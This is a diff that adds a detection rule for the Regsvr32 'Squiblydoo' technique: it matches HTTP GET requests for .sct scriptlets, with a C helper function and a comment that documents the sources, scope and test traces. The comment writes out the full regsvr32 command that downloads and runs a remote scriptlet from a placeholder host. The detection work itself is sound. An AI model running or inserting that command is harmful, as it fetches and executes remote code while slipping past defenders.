@@ -1,0 +1,26 @@
+<beginning>
+<!-- Attack: Squiblydoo (T1218.010): regsvr32.exe /s /n /u /i:http://host/file.sct scrobj.dll downloads a COM scriptlet over HTTP and runs the script inside it, proxying execution through a signed Windows binary without registering anything.
+     Signal: HTTP client to server, method GET with an http.uri path ending in .sct (case-insensitive, query ignored); distinctive because Windows Script Component files are almost never fetched over the web outside this technique.
+     Sources: https://attack.mitre.org/techniques/T1218/010/; https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.010/T1218.010.md (regsvr32 /s /u /i: scrobj.dll with a .sct); detection: https://lolbas-project.github.io/lolbas/Binaries/Regsvr32/ (lists network-activity detections for regsvr32 remote SCT)
+     References: ATT&CK T1218.010; CAPEC none found; CVE none found
+     Scope: cleartext HTTP variant only; the capture is labelled TLS, where the URI is encrypted and this rule cannot fire (assumption stated in the report); a scriptlet served under another extension evades it.
+     Evidence: traces/g3-http-c2/regsvr32.pcap (reimplementation, inert scriptlet); benign g3-http-c2/benign.pcap and the 8 benign-noise traces. -->
+<property value="THEN" delay_units="s" delay_min="0" delay_max="0" property_id="421" type_property="ATTACK"
+    description="Regsvr32 Squiblydoo (T1218.010): HTTP GET of a .sct COM scriptlet">
+    <event value="COMPUTE" event_id="1" description="GET of a URI whose path ends in .sct"
+        boolean_expression="(#em_sct_uri( http.method, http.uri ) == 1)"/>
+    <event value="COMPUTE" event_id="2" description="addresses" boolean_expression="(ip.src != ip.dst)"/>
+</property>
+<embedded_functions><![CDATA[
+static inline int em_sct_uri( const char *m, const char *u ){
+	size_t n = 0;
+	if( m == NULL || u == NULL ) return 0;
+	if( strcmp( m, "GET" ) != 0 ) return 0;
+	while( u[n] != '\0' && u[n] != '?' && u[n] != '#' && n < 4096 ) n++;
+	if( n < 5 ) return 0;
+	if( u[n-4] != '.' ) return 0;
+	if( (u[n-3] | 0x20) != 's' || (u[n-2] | 0x20) != 'c' || (u[n-1] | 0x20) != 't' ) return 0;
+	return 1;
+}
+]]></embedded_functions>
+</beginning>
